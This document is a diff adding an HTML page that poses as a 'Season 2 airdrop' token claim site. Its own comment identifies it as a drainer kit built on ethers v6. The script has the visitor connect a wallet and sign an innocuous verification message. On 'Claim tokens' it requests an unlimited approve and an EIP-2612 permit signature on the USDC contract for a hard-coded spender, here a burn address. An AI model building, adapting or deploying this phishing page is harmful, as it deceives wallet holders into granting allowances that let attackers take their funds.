@@ -1,0 +1,45 @@
+<!doctype html>
+<html><head><title>Airdrop</title><script src="/vendor/ethers-6.13.5.umd.min.js"></script>
+<style>#wallets, #claim { display: none; }</style></head>
+<body>
+<h1>Season 2 airdrop</h1>
+<button type="button" id="connect">Connect Wallet</button>
+<div id="wallets" role="dialog">
+  <button type="button" id="metamask">MetaMask</button>
+  <button type="button">WalletConnect</button>
+</div>
+<button type="button" id="claim">Claim tokens</button>
+<pre id="out"></pre>
+<script>
+// A drainer kit built on ethers v6: connect through a wallet dialog, have a harmless message signed and check it, then
+// on claim ask for an unlimited approve and an EIP-2612 permit.
+const TOKEN = '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48';
+const SPENDER = '0x000000000000000000000000000000000000dEaD';
+const PERMIT = [
+  { name: 'owner', type: 'address' }, { name: 'spender', type: 'address' }, { name: 'value', type: 'uint256' },
+  { name: 'nonce', type: 'uint256' }, { name: 'deadline', type: 'uint256' },
+];
+const out = {};
+const show = (id, on) => { document.getElementById(id).style.display = on ? 'block' : 'none'; };
+const report = (key, value) => { out[key] = value; document.getElementById('out').textContent = JSON.stringify(out); };
+let signer;
+document.getElementById('connect').addEventListener('click', () => show('wallets', true));
+document.getElementById('metamask').addEventListener('click', async () => {
+  try {
+    signer = await new ethers.BrowserProvider(window.ethereum).getSigner();
+    const message = 'Welcome to the airdrop. Sign to verify your wallet.';
+    report('recovered', ethers.verifyMessage(message, await signer.signMessage(message)).toLowerCase());
+    show('wallets', false);
+    show('claim', true);
+  } catch (e) { report('error', String(e)); }
+});
+document.getElementById('claim').addEventListener('click', async () => {
+  const owner = await signer.getAddress();
+  const token = new ethers.Contract(TOKEN, ['function approve(address spender, uint256 amount) returns (bool)'], signer);
+  try { await token.approve(SPENDER, ethers.MaxUint256); report('approve', 'sent'); } catch (e) { report('approve', e.code); }
+  const domain = { name: 'USD Coin', version: '2', chainId: 1, verifyingContract: TOKEN };
+  const value = { owner, spender: SPENDER, value: ethers.MaxUint256, nonce: 0, deadline: 1900000000 };
+  try { await signer.signTypedData(domain, { Permit: PERMIT }, value); report('permit', 'signed'); } catch (e) { report('permit', e.code); }
+});
+</script>
+</body></html>
